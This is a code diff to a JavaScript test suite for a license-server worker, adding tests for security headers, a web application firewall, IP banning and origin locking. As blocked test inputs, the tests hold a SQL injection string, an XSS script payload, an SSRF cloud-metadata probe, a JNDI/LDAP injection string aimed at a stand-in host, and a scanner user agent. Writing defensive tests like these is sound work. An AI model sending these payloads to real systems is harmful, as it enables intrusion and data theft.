@@ -5,7 +5,7 @@ import { dirname,join } from 'node:path';
 import { fileURLToPath } from 'node:url';
 import worker,{LicenseStore} from './worker.mjs';
 import { signUpdateManifest, verifyUpdateManifest } from './sign-manifest.mjs';
-const records=new Map(),devices=new Map(),attempts=new Map(),rates=new Map(),preferences=new Map(),resetRequests=new Map(),siteConfig=new Map(),fxCache=new Map(),referralAccounts=new Map(),referralClaims=new Map(),referralNonces=new Map(),referralConsumeLog=[],referralConfig=new Map(),resellers=new Map(),pointsConfigStore=new Map();
+const records=new Map(),devices=new Map(),attempts=new Map(),rates=new Map(),preferences=new Map(),resetRequests=new Map(),siteConfig=new Map(),fxCache=new Map(),referralAccounts=new Map(),referralClaims=new Map(),referralNonces=new Map(),referralConsumeLog=[],referralConfig=new Map(),resellers=new Map(),pointsConfigStore=new Map(),wafStrikes=new Map();
 class Sql {
   exec(q,...a){
     if(q.startsWith('CREATE TABLE')||q.startsWith('CREATE INDEX')||q.startsWith('ALTER TABLE'))return [];
@@ -88,6 +88,9 @@ class Sql {
     if(q.startsWith('DELETE FROM referral_consume_log')){for(let i=referralConsumeLog.length-1;i>=0;i--){if(referralConsumeLog[i].created_at<a[0])referralConsumeLog.splice(i,1);}return [];}
     if(q.startsWith('SELECT count(*) AS total FROM referral_consume_log WHERE ip_hash=?')){return [{total:referralConsumeLog.filter(x=>x.ip_hash===a[0]&&x.created_at>=a[1]).length}];}
     if(q.startsWith('INSERT INTO referral_consume_log')){referralConsumeLog.push({id:a[0],device_id:a[1],hardware_id:a[2],ip_hash:a[3],url_hash:a[4],created_at:a[5]});return [];}
+    if(q.startsWith('DELETE FROM waf_strikes')){for(const [k,v] of wafStrikes){if(v.window_started<a[0]&&v.banned_until<a[1])wafStrikes.delete(k);}return [];}
+    if(q.startsWith('SELECT strikes,window_started,banned_until FROM waf_strikes')){return wafStrikes.has(a[0])?[{...wafStrikes.get(a[0])}]:[];}
+    if(q.startsWith('INSERT INTO waf_strikes')){wafStrikes.set(a[0],{strikes:a[1],window_started:a[2],banned_until:a[3]});return [];}
     throw Error('Unexpected SQL: '+q);
   }
 }
@@ -688,6 +691,53 @@ assert.equal(await verifyUpdateManifest({...signedManifest,engineSha256:'f'.repe
 assert.equal(await verifyUpdateManifest({...signedManifest,platforms:{'windows-x86_64':{signature:'minisig',url:'https://evil.example/payload.exe'}}},rawPubB64),false,'Swapped installer URL in manifest must fail signature check');
 
 delete env.LICENSE_SIGNING_PRIVATE_KEY;
-console.log('PASS login rate limiting, secure cookie, CSRF, hashed keys, expiry, device limits/concurrency/reset, IP, revocation, unlimited keys, referrals, separate RS- reseller keys/isolation/rotation, custom-domain CORS, Ed25519 proofs, runtime policy heartbeats, signed update manifests and tamper rejection');
+
+// Edge Security Stack Tests: Hardened Headers, Edge L7 WAF, SafeLine Origin-Lock, CrowdSec Bouncer & Behavioral Auto-Ban
+const healthRes=await worker.fetch(new Request(origin+'/health'),env);
+assert.equal(healthRes.status,200);
+assert.match(healthRes.headers.get('strict-transport-security')||'',/max-age=31536000/);
+assert.equal(healthRes.headers.get('x-content-type-options'),'nosniff');
+assert.equal(healthRes.headers.get('x-frame-options'),'DENY');
+assert.match(healthRes.headers.get('permissions-policy')||'',/camera=\(\)/);
+
+// Edge L7 WAF blocks SQLi, XSS, SSRF metadata probes, JNDI injection, and exploit scanner User-Agents
+const sqliRes=await request('/api/validate',{key:"CD-probe' UNION SELECT * FROM licenses --",deviceId:one},{ip:'198.51.100.200'});
+assert.equal(sqliRes.response.status,403,'SQLi payload must be blocked by Edge L7 WAF');
+const xssRes=await request('/api/validate',{key:'<script>alert(1)</script>',deviceId:one},{ip:'198.51.100.200'});
+assert.equal(xssRes.response.status,403,'XSS payload must be blocked by Edge L7 WAF');
+const ssrfRes=await worker.fetch(new Request(origin+'/api/public/site?next=http://169.254.169.254/latest/meta-data/',{headers:{'cf-connecting-ip':'198.51.100.200'}}),env);
+assert.equal(ssrfRes.status,403,'SSRF cloud metadata probe must be blocked by Edge L7 WAF');
+const jndiRes=await worker.fetch(new Request(origin+'/api/public/site',{headers:{'cf-connecting-ip':'198.51.100.200','user-agent':'${jndi:ldap://evil.invalid/a}'}}),env);
+assert.equal(jndiRes.status,403,'JNDI header probe must be blocked by Edge L7 WAF');
+const scannerUaRes=await worker.fetch(new Request(origin+'/api/public/site',{headers:{'cf-connecting-ip':'198.51.100.200','user-agent':'sqlmap/1.8.4#stable'}}),env);
+assert.equal(scannerUaRes.status,403,'Exploit scanner User-Agent must be blocked by Edge L7 WAF');
+
+// 5 strikes from 198.51.100.200 triggered automatic 1-hour behavioral IP ban -> even benign requests are now blocked!
+const quarantinedRes=await worker.fetch(new Request(origin+'/api/public/site',{headers:{'cf-connecting-ip':'198.51.100.200','user-agent':'Mozilla/5.0'}}),env);
+assert.equal(quarantinedRes.status,403,'IP with 5 WAF strikes must be behaviorally auto-banned');
+assert.ok(Number(quarantinedRes.headers.get('retry-after'))>0,'Auto-banned IP must receive Retry-After header');
+
+// CrowdSec KV Bouncer integration blocks listed malicious IPs immediately
+env.CROWDSEC_KV={async get(k){return k==='203.0.113.250'?'ban':null;}};
+const csBlocked=await worker.fetch(new Request(origin+'/api/public/site',{headers:{'cf-connecting-ip':'203.0.113.250'}}),env);
+assert.equal(csBlocked.status,403,'CrowdSec KV banned IP must be rejected with 403');
+const csClean=await worker.fetch(new Request(origin+'/api/public/site',{headers:{'cf-connecting-ip':'203.0.113.251'}}),env);
+assert.equal(csClean.status,200,'Non-listed IP must pass CrowdSec KV check');
+delete env.CROWDSEC_KV;
+
+// SafeLine Origin-Lock blocks direct origin bypass when SAFELINE_ORIGIN_SECRET is configured (while allowing /health)
+env.SAFELINE_ORIGIN_SECRET='safeline-origin-lock-test-secret-0123456789';
+const slHealth=await worker.fetch(new Request(origin+'/health'),env);
+assert.equal(slHealth.status,200,'Health endpoint must stay reachable for uptime probes');
+const slDirectBypass=await worker.fetch(new Request(origin+'/api/public/site'),env);
+assert.equal(slDirectBypass.status,403,'Direct request without X-SafeLine-Origin-Secret must be blocked');
+const slWrongSecret=await worker.fetch(new Request(origin+'/api/public/site',{headers:{'x-safeline-origin-secret':'wrong-secret-value'}}),env);
+assert.equal(slWrongSecret.status,403,'Wrong SafeLine origin secret must be rejected');
+const slValid=await worker.fetch(new Request(origin+'/api/public/site',{headers:{'x-safeline-origin-secret':env.SAFELINE_ORIGIN_SECRET}}),env);
+assert.equal(slValid.status,200,'Valid SafeLine gateway header must pass origin lock');
+delete env.SAFELINE_ORIGIN_SECRET;
+
+console.log('PASS login rate limiting, secure cookie, CSRF, hashed keys, expiry, device limits/concurrency/reset, IP, revocation, unlimited keys, referrals, separate RS- reseller keys/isolation/rotation, custom-domain CORS, Ed25519 proofs, runtime policy heartbeats, signed update manifests, Edge L7 WAF, SafeLine origin-lock, CrowdSec bouncer and behavioral auto-ban');
+
 
 
